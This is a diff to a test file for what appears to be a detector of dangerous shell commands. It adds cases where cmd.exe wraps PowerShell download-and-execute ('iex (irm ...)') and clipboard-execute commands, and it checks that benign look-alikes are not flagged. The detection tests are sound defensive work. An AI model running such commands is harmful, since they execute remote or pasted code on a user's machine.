@@ -397,6 +397,12 @@ test('a PowerShell runner right after the powershell word or its flags', () =>
         [`powershell -NoProfile -ExecutionPolicy Bypass iex (irm ${URL})`, 'download-run'],
         [`pwsh -NoProfile iex (Get-Clipboard)`, 'clipboard-run'],
         ['powershell Write-Host iex and curl', null],
+        [`cmd /c powershell iex (irm ${URL})`, 'download-run'],
+        [`cmd.exe /c powershell -NoProfile iex (irm ${URL})`, 'download-run'],
+        [`cmd /k powershell iex (Get-Clipboard)`, 'clipboard-run'],
+        [`cmd /s /c powershell iex (irm ${URL})`, 'download-run'],
+        ['cmd /c powershell Write-Host iex and curl', null],
+        [`cmd /c echo powershell iex (irm ${URL})`, null],
     ]);
 });
 
